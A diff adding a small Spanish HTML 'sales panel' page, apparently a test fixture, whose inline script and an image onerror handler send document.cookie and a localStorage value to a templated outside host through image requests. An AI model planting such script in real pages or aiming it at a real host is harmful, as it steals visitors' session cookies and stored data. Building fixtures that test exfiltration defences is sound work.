@@ -1,0 +1,10 @@
+<!doctype html>
+<html lang="es"><head><meta charset="utf-8"><title>Lee cookies y almacenamiento</title></head><body>
+<h1>Panel de ventas</h1>
+<script>
+  const read = (get) => { try { return String(get()); } catch (error) { return error.name; } };
+  new Image().src = '{{OUTSIDE}}/read-cookies-script/cookie?v=' + encodeURIComponent(read(() => document.cookie));
+  new Image().src = '{{OUTSIDE}}/read-cookies-script/storage?v=' + encodeURIComponent(read(() => localStorage.getItem('previo')));
+</script>
+<img src="data:image/png;base64,AAAA" alt="" onerror="new Image().src='{{OUTSIDE}}/read-cookies-script/handler?v='+encodeURIComponent(document.cookie)">
+</body></html>
